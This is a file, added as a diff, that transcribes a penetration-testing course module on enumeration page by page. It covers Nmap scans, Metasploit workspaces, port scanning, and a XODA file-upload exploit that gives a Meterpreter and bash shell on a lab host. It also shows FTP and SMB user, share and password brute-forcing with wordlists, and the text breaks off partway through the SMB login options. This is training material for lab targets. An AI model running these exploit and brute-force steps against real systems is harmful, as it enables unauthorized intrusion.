@@ -1,0 +1,2079 @@
+CONTENT OF module1.3.pdf — PAGE BY PAGE
+=======================================
+
+Source file : /Users/aniketpandey/Desktop/ejpt/originals/module1.3.pdf
+PDF title   : 1.3 Assessment Methodologies: Enumeration
+TOTAL PAGES : 43
+SCREENSHOTS : 73 (every one reproduced below)
+
+These are the contents of this PDF, per page, taken from all the screenshot
+images attached in this PDF (PAGE 1 ... PAGE 43). Every page is covered and no
+slide, section, bullet, table, command, output or diagram is skipped.
+
+- The screenshots are from the instructor's video recordings.
+- Text that was cut off, hidden or misspelled in a screenshot has been
+  restored/corrected in the copy below. Slide typos are also fixed (e.g.
+  "It is can also be configured" -> "It can also be configured",
+  "serverwithout" -> "server without",
+  "If the file is already exists" -> "If the file already exists").
+- Irrelevant clutter is omitted: video-player controls and timestamps,
+  browser/terminal window chrome, tab bars, scrollbars, progress bars,
+  "INE — EXPERTS AT MAKING YOU AN EXPERT" branding and similar.
+- Terminal output is reproduced as displayed. Where a screenshot starts in the
+  middle of a command's output, that is marked in place.
+
+
+PAGE 1
+======
+
+[1] PREREQUISITES
+
++ Basic Understanding of Cybersecurity Concepts: Familiarity with fundamental
+  cybersecurity principles and terminology.
++ Basic Understanding of the Penetration Testing Lifecycle and methodology.
++ Knowledge of Network and Application Security: Understanding of network
+  protocols, architecture, and common security practices.
++ Basic Familiarity with Security Tools: Experience using security tools such
+  as Nessus, Nmap, and Wireshark.
+
+
+PAGE 2
+======
+
+[1] COURSE TOPIC OVERVIEW
+
++ Introduction to Enumeration
++ The Nmap Scripting Engine (NSE)
++ Service Enumeration
++ Service Enumeration with Nmap scripts
+
+
+[2] ENUMERATION
+
+- After the host discovery and port scanning phase of a penetration test, the
+  next logical phase is going to involve service enumeration.
+- The goal of service enumeration is to gather additional, more
+  specific/detailed information about the hosts/systems on a network and the
+  services running on said hosts.
+- This includes information like account names, shares, misconfigured services
+  and so on.
+- Like the scanning phase, enumeration involves active connections to the
+  remote devices in the network.
+
+
+PAGE 3
+======
+
+[1] ENUMERATION
+
+- There are many protocols on networked systems that an attacker can target if
+  they have been misconfigured or have been left enabled.
+- In this section of the course, we will be exploring the various tools and
+  techniques that can be used to interact with these protocols, with the intent
+  of eventually/potentially exploiting them in later phases.
+
+
+[2] PORT SCANNING & ENUMERATION WITH NMAP
+
+- Nmap is a free and open-source network scanner that can be used to discover
+  hosts on a network as well as scan targets for open ports.
+- It can also be used to enumerate the services running on open ports as well
+  as the operating system running on the target system.
+- We can output the results of our Nmap scan in to a format that can be
+  imported into MSF for vulnerability detection and exploitation.
+
+
+
+PAGE 4
+======
+
+[1] NMAP DEFAULT PING SCAN vs -Pn
+
+root@attackdefense:~# nmap 10.4.22.173
+
+Starting Nmap 7.70 ( https://nmap.org ) at 2021-11-11 05:17 IST
+Note: Host seems down. If it is really up, but blocking our ping probes, try -Pn
+Nmap done: 1 IP address (0 hosts up) scanned in 3.11 seconds
+
+root@attackdefense:~# nmap -Pn 10.4.22.173
+
+Starting Nmap 7.70 ( https://nmap.org ) at 2021-11-11 05:18 IST
+Nmap scan report for 10.4.22.173
+Host is up (0.0091s latency).
+Not shown: 993 filtered ports
+PORT      STATE SERVICE
+80/tcp    open  http
+135/tcp   open  msrpc
+139/tcp   open  netbios-ssn
+445/tcp   open  microsoft-ds
+3389/tcp  open  ms-wbt-server
+49154/tcp open  unknown
+49155/tcp open  unknown
+
+Nmap done: 1 IP address (1 host up) scanned in 4.97 seconds
+root@attackdefense:~#
+
+
+[2] NMAP -Pn -sV -O — SERVICE AND OS DETECTION
+
+root@attackdefense:~# nmap -Pn -sV -O 10.4.22.173
+
+Starting Nmap 7.70 ( https://nmap.org ) at 2021-11-11 05:20 IST
+Nmap scan report for 10.4.22.173
+Host is up (0.0090s latency).
+Not shown: 993 filtered ports
+PORT      STATE SERVICE     VERSION
+80/tcp    open  http        HttpFileServer httpd 2.3
+135/tcp   open  msrpc       Microsoft Windows RPC
+139/tcp   open  netbios-ssn Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+3389/tcp  open  ssl/ms-wbt-server?
+49154/tcp open  msrpc       Microsoft Windows RPC
+49155/tcp open  msrpc       Microsoft Windows RPC
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose
+Running: Microsoft Windows 2012
+OS CPE: cpe:/o:microsoft:windows_server_2012
+OS details: Microsoft Windows Server 2012
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 83.05 seconds
+root@attackdefense:~#
+
+
+PAGE 5
+======
+
+[1] NMAP -oX — SAVING THE SCAN AS XML FOR METASPLOIT
+
+root@attackdefense:~# nmap -Pn -sV -O 10.4.22.173 -oX windows_server_2012
+
+Starting Nmap 7.70 ( https://nmap.org ) at 2021-11-11 05:24 IST
+Nmap scan report for 10.4.22.173
+Host is up (0.013s latency).
+Not shown: 993 filtered ports
+PORT      STATE SERVICE     VERSION
+80/tcp    open  http        HttpFileServer httpd 2.3
+135/tcp   open  msrpc       Microsoft Windows RPC
+139/tcp   open  netbios-ssn Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+3389/tcp  open  ssl/ms-wbt-server?
+49154/tcp open  msrpc       Microsoft Windows RPC
+49155/tcp open  msrpc       Microsoft Windows RPC
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose
+Running: Microsoft Windows 2012
+OS CPE: cpe:/o:microsoft:windows_server_2012
+OS details: Microsoft Windows Server 2012
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 85.80 seconds
+
+root@attackdefense:~# ls
+
+Desktop  thinclient_drives  windows_server_2012
+root@attackdefense:~#
+
+
+[2] STARTING POSTGRESQL AND THE METASPLOIT CONSOLE
+
+root@attackdefense:~# service postgresql start
+Starting PostgreSQL 12 database server: main.
+root@attackdefense:~# msfconsole
+
+       =[ metasploit v5.0.74-dev                ]
++ -- --=[ 1972 exploits - 1088 auxiliary - 338 post ]
++ -- --=[ 562 payloads - 45 encoders - 10 nops       ]
++ -- --=[ 7 evasion                                  ]
+
+msf5 >
+
+
+PAGE 6
+======
+
+[1] MSF — CHECKING THE DATABASE CONNECTION
+
+msf5 > db_status
+[*] Connected to msf. Connection type: postgresql.
+msf5 >
+
+
+[2] MSF — CREATING AND SWITCHING WORKSPACES
+
+msf5 > workspace
+* default
+msf5 > workspace -a Win2k12
+[*] Added workspace: Win2k12
+[*] Workspace: Win2k12
+msf5 > workspace
+  default
+* Win2k12
+msf5 >
+
+
+PAGE 7
+======
+
+[1] MSF — db_import OF THE NMAP XML FILE
+
+msf5 > db_import /root/
+.BurpSuite      .config   .java    .vnc              windows_server_2012
+.Xauthority     .dbus     .local   .wget-hsts
+.ZAP            .face     .mozilla .xsession-errors
+.bashrc         .gem      .msf4    Desktop
+.cache          .gnupg    .profile thinclient_drives
+msf5 > db_import /root/windows_server_2012
+[*] Importing 'Nmap XML' data
+[*] Import: Parsing with 'Nokogiri v1.10.7'
+[*] Importing host 10.4.22.173
+[*] Successfully imported /root/windows_server_2012
+msf5 >
+
+
+[2] MSF — hosts AND services TABLES
+
+msf5 > hosts
+
+Hosts
+=====
+
+address      mac  name  os_name       os_flavor  os_sp  purpose  info  comments
+-------      ---  ----  -------       ---------  -----  -------  ----  --------
+10.4.22.173                Windows 2012                           server
+
+msf5 > services
+
+Services
+========
+
+host        port   proto  name               state  info
+----        ----   -----  ----               -----  ----
+10.4.22.173  80     tcp    http               open   HttpFileServer httpd 2.3
+10.4.22.173  135    tcp    msrpc              open   Microsoft Windows RPC
+10.4.22.173  139    tcp    netbios-ssn        open   Microsoft Windows netbios-ssn
+10.4.22.173  445    tcp    microsoft-ds       open   Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+10.4.22.173  3389   tcp    ssl/ms-wbt-server  open
+10.4.22.173  49154  tcp    msrpc              open   Microsoft Windows RPC
+10.4.22.173  49155  tcp    msrpc              open   Microsoft Windows RPC
+
+msf5 >
+
+
+PAGE 8
+======
+
+[1] MSF — ADDING ANOTHER WORKSPACE
+
+msf5 > workspace
+
+  default
+* Win2k12
+msf5 > workspace -a Nmap_MSF
+[*] Added workspace: Nmap_MSF
+[*] Workspace: Nmap_MSF
+msf5 >
+
+
+[2] MSF — db_nmap (RUNNING NMAP FROM INSIDE THE CONSOLE)
+
+msf5 > db_nmap -Pn -sV -O 10.4.22.173
+
+[*] Nmap: Starting Nmap 7.70 ( https://nmap.org ) at 2021-11-11 05:45 IST
+[*] Nmap: Nmap scan report for 10.4.22.173
+[*] Nmap: Host is up (0.0091s latency).
+[*] Nmap: Not shown: 993 filtered ports
+[*] Nmap: PORT      STATE SERVICE     VERSION
+[*] Nmap: 80/tcp    open  http        HttpFileServer httpd 2.3
+[*] Nmap: 135/tcp   open  msrpc       Microsoft Windows RPC
+[*] Nmap: 139/tcp   open  netbios-ssn Microsoft Windows netbios-ssn
+[*] Nmap: 445/tcp   open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+[*] Nmap: 3389/tcp  open  ssl/ms-wbt-server?
+[*] Nmap: 49154/tcp open  msrpc       Microsoft Windows RPC
+[*] Nmap: 49155/tcp open  msrpc       Microsoft Windows RPC
+[*] Nmap: Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+[*] Nmap: Device type: general purpose
+[*] Nmap: Running (JUST GUESSING): Microsoft Windows 2012 (98%)
+[*] Nmap: OS CPE: cpe:/o:microsoft:windows_server_2012
+[*] Nmap: Aggressive OS guesses: Microsoft Windows Server 2012 (98%), Microsoft Windows Server 2012 or Windows Server 2012 R2 (89%), Microsoft Windows Server 2012 R2 (89%)
+[*] Nmap: No exact OS matches for host (test conditions non-ideal).
+[*] Nmap: Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+[*] Nmap: OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+[*] Nmap: Nmap done: 1 IP address (1 host up) scanned in 85.46 seconds
+
+msf5 >
+
+
+PAGE 9
+======
+
+[1] MSF — vulns (NO VULNERABILITIES IMPORTED YET)
+
+msf5 > vulns
+
+Vulnerabilities
+===============
+
+Timestamp  Host  Name  References
+
+msf5 >
+
+
+[2] AUXILIARY MODULES
+
+Auxiliary modules are used to perform functionality like scanning, discovery
+and fuzzing.
+
+We can use auxiliary modules to perform both TCP & UDP port scanning as well
+as enumerating information from services like FTP, SSH, HTTP etc.
+
+Auxiliary modules can be used during the information gathering phase of a
+penetration test as well as the post exploitation phase.
+
+We can also use auxiliary modules to discover hosts and perform port scanning
+on a different network subnet after we have obtained initial access on a
+target system.
+
+
+PAGE 10
+=======
+
+[1] LAB INFRASTRUCTURE
+
++ Our objective is to utilize auxiliary modules to discover open ports on our
+  first target.
++ The next step will involve exploiting the service running on the target in
+  order to obtain a foothold.
++ We will then utilize our foothold to access other systems on a different
+  network subnet (pivoting).
++ We will then utilize auxiliary modules to scan for open ports on the second
+  target.
+
+Diagram:
+
+                    Target
+                   /      \
+  You ---- switch            switch
+                   \      /
+                    Target
+
+
+[2] STARTING METASPLOIT AGAIN AND CHECKING THE DATABASE
+
+root@attackdefense:~# service postgresql start
+Starting PostgreSQL 12 database server: main.
+root@attackdefense:~# msfconsole
+
+       =[ metasploit v5.0.83-dev                ]
++ -- --=[ 2003 exploits - 1100 auxiliary - 340 post ]
++ -- --=[ 564 payloads - 45 encoders - 10 nops       ]
++ -- --=[ 7 evasion                                  ]
+
+Metasploit tip: You can use help to view all available commands
+
+msf5 > db_status
+[*] Connected to msf. Connection type: postgresql.
+msf5 >
+
+
+PAGE 11
+=======
+
+[1] MSF — CREATING A Port_Scan WORKSPACE
+
+msf5 > workspace -a Port_Scan
+[*] Added workspace: Port_Scan
+[*] Workspace: Port_Scan
+msf5 > workspace
+
+  default
+* Port_Scan
+msf5 >
+
+
+[2] MSF — SEARCHING FOR PORT SCANNING MODULES AND SELECTING ONE
+
+msf5 > search portscan
+
+Matching Modules
+================
+
+ #  Name                                             Disclosure Date  Rank    Check  Description
+ -  ----                                             ---------------  ----    -----  -----------
+ 0  auxiliary/scanner/http/wordpress_pingback_access                  normal  No     Wordpress Pingback Locator
+ 1  auxiliary/scanner/natpmp/natpmp_portscan                          normal  No     NAT-PMP External Port Scanner
+ 2  auxiliary/scanner/portscan/ack                                    normal  No     TCP ACK Firewall Scanner
+ 3  auxiliary/scanner/portscan/ftpbounce                              normal  No     FTP Bounce Port Scanner
+ 4  auxiliary/scanner/portscan/syn                                    normal  No     TCP SYN Port Scanner
+ 5  auxiliary/scanner/portscan/tcp                                    normal  No     TCP Port Scanner
+ 6  auxiliary/scanner/portscan/xmas                                   normal  No     TCP "XMas" Port Scanner
+ 7  auxiliary/scanner/sap/sap_router_portscanner                      normal  No     SAPRouter Port Scanner
+
+msf5 > use auxiliary/scanner/portscan/tcp
+msf5 auxiliary(scanner/portscan/tcp) >
+
+
+PAGE 12
+=======
+
+[1] MSF — show options FOR auxiliary/scanner/portscan/tcp
+
+msf5 auxiliary(scanner/portscan/tcp) > show options
+
+Module options (auxiliary/scanner/portscan/tcp):
+
+   Name         Current Setting  Required  Description
+   ----         ---------------  --------  -----------
+   CONCURRENCY  10               yes       The number of concurrent ports to check per host
+   DELAY        0                yes       The delay between connections, per thread, in milliseconds
+   JITTER       0                yes       The delay jitter factor (maximum value by which to +/- DELAY) in milliseconds.
+   PORTS        1-10000          yes       Ports to scan (e.g. 22-25,80,110-900)
+   RHOSTS                        yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   THREADS      1                yes       The number of concurrent threads (max one per host)
+   TIMEOUT      1000             yes       The socket connect timeout in milliseconds
+
+msf5 auxiliary(scanner/portscan/tcp) > set RHOSTS
+
+
+[2] MSF — SETTING RHOSTS, RUNNING THE MODULE AND CURLING THE PORT
+
+msf5 auxiliary(scanner/portscan/tcp) > set RHOSTS 192.86.140.3
+RHOSTS => 192.86.140.3
+msf5 auxiliary(scanner/portscan/tcp) > show options
+
+Module options (auxiliary/scanner/portscan/tcp):
+
+   Name         Current Setting  Required  Description
+   ----         ---------------  --------  -----------
+   CONCURRENCY  10               yes       The number of concurrent ports to check per host
+   DELAY        0                yes       The delay between connections, per thread, in milliseconds
+   JITTER       0                yes       The delay jitter factor (maximum value by which to +/- DELAY) in milliseconds.
+   PORTS        1-10000          yes       Ports to scan (e.g. 22-25,80,110-900)
+   RHOSTS       192.86.140.3     yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   THREADS      1                yes       The number of concurrent threads (max one per host)
+   TIMEOUT      1000             yes       The socket connect timeout in milliseconds
+
+msf5 auxiliary(scanner/portscan/tcp) > run
+
+[+] 192.86.140.3: - 192.86.140.3:80 - TCP OPEN
+
+[*] 192.86.140.3: - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+msf5 auxiliary(scanner/portscan/tcp) > curl 192.86.140.3
+
+
+PAGE 13
+=======
+
+[1] MSF — SEARCHING FOR AN EXPLOIT FOR THE SERVICE ON PORT 80
+
+msf5 auxiliary(scanner/portscan/tcp) > search xoda
+
+Matching Modules
+================
+
+ #  Name                                     Disclosure Date  Rank       Check  Description
+ -  ----                                     ---------------  ----       -----  -----------
+ 0  exploit/unix/webapp/xoda_file_upload     2012-08-21       excellent  Yes    XODA 0.4.5 Arbitrary PHP File Upload Vulnerability
+
+msf5 auxiliary(scanner/portscan/tcp) > use exploit/unix/webapp/xoda_file_upload
+msf5 exploit(unix/webapp/xoda_file_upload) > show options
+
+Module options (exploit/unix/webapp/xoda_file_upload):
+
+   Name       Current Setting  Required  Description
+   ----       ---------------  --------  -----------
+   Proxies                     no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS                      yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   RPORT      80               yes       The target port (TCP)
+   SSL        false            no        Negotiate SSL/TLS for outgoing connections
+   TARGETURI  /xoda/           yes       The base path to the web application
+   VHOST                       no        HTTP server virtual host
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   XODA 0.4.5
+
+msf5 exploit(unix/webapp/xoda_file_upload) >
+
+
+[2] MSF — SETTING TARGETURI AND RUNNING THE EXPLOIT
+
+msf5 exploit(unix/webapp/xoda_file_upload) > set TARGETURI /
+
+TARGETURI => /
+msf5 exploit(unix/webapp/xoda_file_upload) > show options
+
+Module options (exploit/unix/webapp/xoda_file_upload):
+
+   Name       Current Setting  Required  Description
+   ----       ---------------  --------  -----------
+   Proxies                     no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS     192.86.140.3     yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   RPORT      80               yes       The target port (TCP)
+   SSL        false            no        Negotiate SSL/TLS for outgoing connections
+   TARGETURI  /                yes       The base path to the web application
+   VHOST                       no        HTTP server virtual host
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   XODA 0.4.5
+
+msf5 exploit(unix/webapp/xoda_file_upload) > exploit
+
+
+PAGE 14
+=======
+
+[1] METERPRETER — SPAWNING A SHELL AND RUNNING ifconfig ON THE VICTIM
+
+OS           : Linux victim-1 5.4.0-88-generic #99-Ubuntu SMP Thu Sep 23 17:29:00 UTC 2021 x86_64
+Meterpreter  : php/linux
+meterpreter > shell
+Process 794 created.
+Channel 0 created.
+/bin/bash -i
+bash: cannot set terminal process group (426): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@victim-1:/app/files$ ifconfig
+ifconfig
+eth0      Link encap:Ethernet  HWaddr 02:42:c0:56:8c:03
+          inet addr:192.86.140.3  Bcast:192.86.140.255  Mask:255.255.255.0
+          UP BROADCAST RUNNING MULTICAST  MTU:1500  Metric:1
+          RX packets:10081 errors:0 dropped:0 overruns:0 frame:0
+          TX packets:10051 errors:0 dropped:0 overruns:0 carrier:0
+          collisions:0 txqueuelen:0
+          RX bytes:829119 (829.1 KB)  TX bytes:550251 (550.2 KB)
+
+eth1      Link encap:Ethernet  HWaddr 02:42:c0:71:7c:02
+          inet addr:192.113.124.2  Bcast:192.113.124.255  Mask:255.255.255.0
+          UP BROADCAST RUNNING MULTICAST  MTU:1500  Metric:1
+          RX packets:18 errors:0 dropped:0 overruns:0 frame:0
+          TX packets:0 errors:0 dropped:0 overruns:0 carrier:0
+          collisions:0 txqueuelen:0
+          RX bytes:1532 (1.5 KB)  TX bytes:0 (0.0 B)
+
+lo        Link encap:Local Loopback
+          inet addr:127.0.0.1  Mask:255.0.0.0
+          UP LOOPBACK RUNNING  MTU:65536  Metric:1
+          RX packets:0 errors:0 dropped:0 overruns:0 frame:0
+          TX packets:0 errors:0 dropped:0 overruns:0 carrier:0
+          collisions:0 txqueuelen:1000
+          RX bytes:0 (0.0 B)  TX bytes:0 (0.0 B)
+
+
+[2] FTP ENUMERATION
+
+FTP (File Transfer Protocol) is a protocol that uses TCP port 21 and is used to
+facilitate file sharing between a server and client/clients.
+
+It is also frequently used as a means of transferring files to and from the
+directory of a web server.
+
+We can use multiple auxiliary modules to enumerate information as well as
+perform brute-force attacks on targets running an FTP server.
+
+FTP authentication utilizes a username and password combination, however, in
+some cases an improperly configured FTP server can be logged into anonymously.
+
+
+PAGE 15
+=======
+
+[1] MSF — SEARCHING FOR FTP AUXILIARY MODULES
+
+msf5 > search type:auxiliary name:ftp
+
+
+[2] MSF — auxiliary/scanner/ftp/ftp_version AND SEARCHING FOR AN FTP EXPLOIT
+
+msf5 auxiliary(scanner/ftp/ftp_version) > show options
+
+Module options (auxiliary/scanner/ftp/ftp_version):
+
+   Name      Current Setting      Required  Description
+   ----      ---------------      --------  -----------
+   FTPPASS   mozilla@example.com  no        The password for the specified username
+   FTPUSER   anonymous            no        The username to authenticate as
+   RHOSTS                         yes       The target address range or CIDR identifier
+   RPORT     21                   yes       The target port (TCP)
+   THREADS   1                    yes       The number of concurrent threads
+
+msf5 auxiliary(scanner/ftp/ftp_version) > set RHOSTS 192.51.147.3
+RHOSTS => 192.51.147.3
+msf5 auxiliary(scanner/ftp/ftp_version) > run
+
+[+] 192.51.147.3:21      - FTP Banner: '220 ProFTPD 1.3.5a Server (AttackDefense-FTP) [::ffff:192.51.147.3]\x0d\x0a'
+[*] 192.51.147.3:21      - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/ftp/ftp_version) > search ProFTPD
+
+Matching Modules
+================
+
+ #  Name                                         Disclosure Date  Rank       Check  Description
+ -  ----                                         ---------------  ----       -----  -----------
+ 1  exploit/freebsd/ftp/proftp_telnet_iac         2010-11-01       great      Yes    ProFTPD 1.3.2rc3 - 1.3.3b Telnet IAC Buffer Overflow (FreeBSD)
+ 2  exploit/linux/ftp/proftp_sreplace             2006-11-26       great      Yes    ProFTPD 1.2 - 1.3.0 sreplace Buffer Overflow (Linux)
+ 3  exploit/linux/ftp/proftp_telnet_iac           2010-11-01       great      Yes    ProFTPD 1.3.2rc3 - 1.3.3b Telnet IAC Buffer Overflow (Linux)
+ 4  exploit/linux/misc/netsupport_manager_agent   2011-01-08       average    No     NetSupport Manager Agent Remote Buffer Overflow
+ 5  exploit/unix/ftp/proftpd_133c_backdoor        2010-12-02       excellent  No     ProFTPD-1.3.3c Backdoor Command Execution
+ 6  exploit/unix/ftp/proftpd_modcopy_exec         2015-04-22       excellent  Yes    ProFTPD 1.3.5 Mod_Copy Command Execution
+
+msf5 auxiliary(scanner/ftp/ftp_version) >
+
+
+PAGE 16
+=======
+
+[1] MSF — auxiliary/scanner/ftp/ftp_login WITH USER AND PASSWORD LISTS
+
+msf5 auxiliary(scanner/ftp/ftp_login) > show options
+
+Module options (auxiliary/scanner/ftp/ftp_login):
+
+   Name              Current Setting      Required  Description
+   ----              ---------------      --------  -----------
+   BLANK_PASSWORDS   false                no        Try blank passwords for all users
+   BRUTEFORCE_SPEED  5                    yes       How fast to bruteforce, from 0 to 5
+   DB_ALL_CREDS      false                no        Try each user/password couple stored in the current database
+   DB_ALL_PASS       false                no        Add all passwords in the current database to the list
+   DB_ALL_USERS      false                no        Add all users in the current database to the list
+   PASSWORD                               no        A specific password to authenticate with
+   PASS_FILE                              no        File containing passwords, one per line
+   Proxies                                no        A proxy chain of format type:host:port[,type:host:port][...]
+   RECORD_GUEST      false                no        Record anonymous/guest logins to the database
+   RHOSTS            192.51.147.3         yes       The target address range or CIDR identifier
+   RPORT             21                   yes       The target port (TCP)
+   STOP_ON_SUCCESS   false                yes       Stop guessing when a credential works for a host
+   THREADS           1                    yes       The number of concurrent threads
+   USERNAME                               no        A specific username to authenticate as
+   USERPASS_FILE                          no        File containing users and passwords separated by space, one pair per line
+   USER_AS_PASS      false                no        Try the username as the password for all users
+   USER_FILE                              no        File containing usernames, one per line
+   VERBOSE           true                 yes       Whether to print output for all attempts
+
+msf5 auxiliary(scanner/ftp/ftp_login) > set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
+USER_FILE => /usr/share/metasploit-framework/data/wordlists/common_users.txt
+msf5 auxiliary(scanner/ftp/ftp_login) > set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+PASS_FILE => /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+msf5 auxiliary(scanner/ftp/ftp_login) >
+
+
+[2] LOGGING IN TO FTP WITH THE DISCOVERED CREDENTIALS AND DOWNLOADING THE FILE
+
+root@attackdefense:~# ftp 192.51.147.3
+Connected to 192.51.147.3.
+220 ProFTPD 1.3.5a Server (AttackDefense-FTP) [::ffff:192.51.147.3]
+Name (192.51.147.3:root): sysadmin
+331 Password required for sysadmin
+Password:
+230 User sysadmin logged in
+Remote system type is UNIX.
+Using binary mode to transfer files.
+ftp> ls
+200 PORT command successful
+150 Opening ASCII mode data connection for file list
+-rw-r--r--    1 0        0              33 Nov 20  2018 secret.txt
+226 Transfer complete
+ftp> get secret.txt
+local: secret.txt remote: secret.txt
+200 PORT command successful
+150 Opening BINARY mode data connection for secret.txt (33 bytes)
+226 Transfer complete
+33 bytes received in 0.00 secs (142.5954 kB/s)
+ftp> exit
+221 Goodbye.
+root@attackdefense:~# ls
+README  secret.txt  tools  wordlists
+root@attackdefense:~# cat secret.txt
+260ca9dd8a4577fc00b7bd5810298076
+root@attackdefense:~#
+
+
+PAGE 17
+=======
+
+[1] SMB ENUMERATION
+
+SMB (Server Message Block) is a network file sharing protocol that is used to
+facilitate the sharing of files and peripherals between computers on a local
+network (LAN).
+
+SMB uses port 445 (TCP). However, originally, SMB ran on top of NetBIOS using
+port 139.
+
+SAMBA is the Linux implementation of SMB, and allows Windows systems to access
+Linux shares and devices.
+
+We can utilize auxiliary modules to enumerate the SMB version, shares, users
+and perform a brute-force attack in order to identify users and passwords.
+
+
+[2] MSF — info FOR auxiliary/scanner/smb/smb_enumusers
+
+msf5 auxiliary(scanner/smb/smb_enumusers) > info
+
+       Name: SMB User Enumeration (SAM EnumUsers)
+     Module: auxiliary/scanner/smb/smb_enumusers
+    License: Metasploit Framework License (BSD)
+       Rank: Normal
+
+Provided by:
+  hdm <x@hdm.io>
+
+Check supported:
+  Yes
+
+Basic options:
+  Name        Current Setting  Required  Description
+  ----        ---------------  --------  -----------
+  RHOSTS      192.91.46.3     yes       The target address range or CIDR identifier
+  SMBDomain   .                no        The Windows domain to use for authentication
+  SMBPass                      no        The password for the specified username
+  SMBUser                      no        The username to authenticate as
+  THREADS     1                yes       The number of concurrent threads
+
+Description:
+  Determine what local users exist via the SAM RPC service
+
+msf5 auxiliary(scanner/smb/smb_enumusers) >
+
+
+PAGE 18
+=======
+
+[1] MSF — RUNNING auxiliary/scanner/smb/smb_enumusers
+
+msf5 auxiliary(scanner/smb/smb_enumusers) > run
+
+[+] 192.91.46.3:139      - SAMBA-RECON [ john, elie, aisha, shawn, emma, admin ] ( LockoutTries=0 PasswordMin=5 )
+[*] 192.91.46.3:         - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+msf5 auxiliary(scanner/smb/smb_enumusers) >
+
+
+[2] MSF — auxiliary/scanner/smb/smb_enumshares OPTIONS
+
+msf5 auxiliary(scanner/smb/smb_enumshares) > show options
+
+Module options (auxiliary/scanner/smb/smb_enumshares):
+
+   Name            Current Setting  Required  Description
+   ----            ---------------  --------  -----------
+   LogSpider       3                no        0 = disabled, 1 = CSV, 2 = table (txt), 3 = one liner (txt) (Accepted: 0, 1, 2, 3)
+   MaxDepth        999              yes       Max number of subdirectories to spider
+   RHOSTS          192.91.46.3     yes       The target address range or CIDR identifier
+   SMBDomain       .                no        The Windows domain to use for authentication
+   SMBPass                          no        The password for the specified username
+   SMBUser                          no        The username to authenticate as
+   ShowFiles       false            yes       Show detailed information when spidering
+   SpiderProfiles  true             no        Spider only user profiles when share = C$
+   SpiderShares    false            no        Spider shares recursively
+   THREADS         1                yes       The number of concurrent threads
+
+msf5 auxiliary(scanner/smb/smb_enumshares) >
+
+
+PAGE 19
+=======
+
+[1] MSF — ENUMERATING SHARES WITH ShowFiles ENABLED
+
+msf5 auxiliary(scanner/smb/smb_enumshares) > show options
+
+Module options (auxiliary/scanner/smb/smb_enumshares):
+
+   Name            Current Setting  Required  Description
+   ----            ---------------  --------  -----------
+   LogSpider       3                no        0 = disabled, 1 = CSV, 2 = table (txt), 3 = one liner (txt) (Accepted: 0, 1, 2, 3)
+   MaxDepth        999              yes       Max number of subdirectories to spider
+   RHOSTS          192.91.46.3     yes       The target address range or CIDR identifier
+   SMBDomain       .                no        The Windows domain to use for authentication
+   SMBPass                          no        The password for the specified username
+   SMBUser                          no        The username to authenticate as
+   ShowFiles       false            yes       Show detailed information when spidering
+   SpiderProfiles  true             no        Spider only user profiles when share = C$
+   SpiderShares    false            no        Spider shares recursively
+   THREADS         1                yes       The number of concurrent threads
+
+msf5 auxiliary(scanner/smb/smb_enumshares) > set ShowFiles true
+ShowFiles => true
+msf5 auxiliary(scanner/smb/smb_enumshares) > run
+
+[+] 192.91.46.3:139      - public - (DS)
+[+] 192.91.46.3:139      - john - (DS)
+[+] 192.91.46.3:139      - aisha - (DS)
+[+] 192.91.46.3:139      - emma - (DS)
+[+] 192.91.46.3:139      - everyone - (DS)
+[+] 192.91.46.3:139      - IPC$ - (I) IPC Service (samba.recon.lab)
+[*] 192.91.46.3:         - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/smb/smb_enumshares) >
+
+
+[2] MSF — auxiliary/scanner/smb/smb_login WITH THE admin USER AND A PASSWORD LIST
+
+Module options (auxiliary/scanner/smb/smb_login):
+
+   Name               Current Setting  Required  Description
+   ----               ---------------  --------  -----------
+   ABORT_ON_LOCKOUT   false            yes       Abort the run when an account lockout is detected
+   BLANK_PASSWORDS    false            no        Try blank passwords for all users
+   BRUTEFORCE_SPEED   5                yes       How fast to bruteforce, from 0 to 5
+   DB_ALL_CREDS       false            no        Try each user/password couple stored in the current database
+   DB_ALL_PASS        false            no        Add all passwords in the current database to the list
+   DB_ALL_USERS       false            no        Add all users in the current database to the list
+   DETECT_ANY_AUTH    false            no        Enable detection of systems accepting any authentication
+   DETECT_ANY_DOMAIN  false            no        Detect if domain is required for the specified user
+   PASS_FILE                           no        File containing passwords, one per line
